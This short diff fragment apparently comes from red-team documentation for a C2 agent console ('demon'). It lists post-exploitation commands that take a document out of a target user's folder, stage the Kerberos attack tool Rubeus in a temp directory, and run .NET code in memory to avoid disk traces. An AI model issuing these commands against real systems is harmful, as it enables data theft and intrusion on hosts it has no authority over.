@@ -228,7 +228,7 @@ demon> shell ipconfig /all
 demon> proc list
 
 # File operations
-demon> download C:\Users\<USER>\Documents\sensitive.docx
+demon> download C:\Users\target\Documents\sensitive.docx
 demon> upload /tools/Rubeus.exe C:\Windows\Temp\r.exe
 
 # In-memory .NET execution (no disk touch)
